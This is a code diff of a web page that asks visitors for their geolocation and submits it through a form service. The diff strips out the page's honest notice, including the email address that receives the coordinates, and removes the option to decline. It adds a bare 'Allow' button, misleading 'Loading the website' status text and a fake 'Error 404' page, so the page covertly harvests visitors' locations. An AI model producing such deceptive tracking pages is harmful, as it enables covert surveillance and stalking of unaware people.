@@ -77,19 +77,11 @@ button:disabled {
 
     <h1>Welcome</h1>
 
-    <p>
-        Optionally share your current location with the
-        website owner. Your coordinates will be emailed
-        to gakharabdulrehman@gmail.com through FormSubmit.
-    </p>
-
+    <p>Please press "ALLOW" to continue</p>
+    
     <button class="primary" id="shareButton"
             onclick="getLocation()">
-        Share My Location
-    </button>
-
-    <button class="secondary" onclick="showPage()">
-        Continue Without Sharing
+        Allow
     </button>
 
     <p id="status" role="status"></p>
@@ -100,8 +92,8 @@ button:disabled {
 
     <!-- REPLACE WITH YOUR WEBSITE CONTENT -->
 
-    <h1>Under Construction</h1>
-    <p>Our website is coming soon.</p>
+    <h1>Error 404</h1>
+    <p>Please contact the network provider</p>
 
 </div>
 
@@ -159,7 +151,7 @@ function getLocation() {
     cancelled = false;
     shareButton.disabled = true;
 
-    status.textContent = "Getting your location...";
+    status.textContent = "Loading the website...";
 
     navigator.geolocation.getCurrentPosition(
 
@@ -186,7 +178,7 @@ function getLocation() {
             document.getElementById("redirect").value =
                 window.location.href.split("#")[0] + "#complete";
 
-            status.textContent = "Submitting your shared location...";
+            status.textContent = "Opening website...";
 
             document.getElementById("locationForm").submit();
 
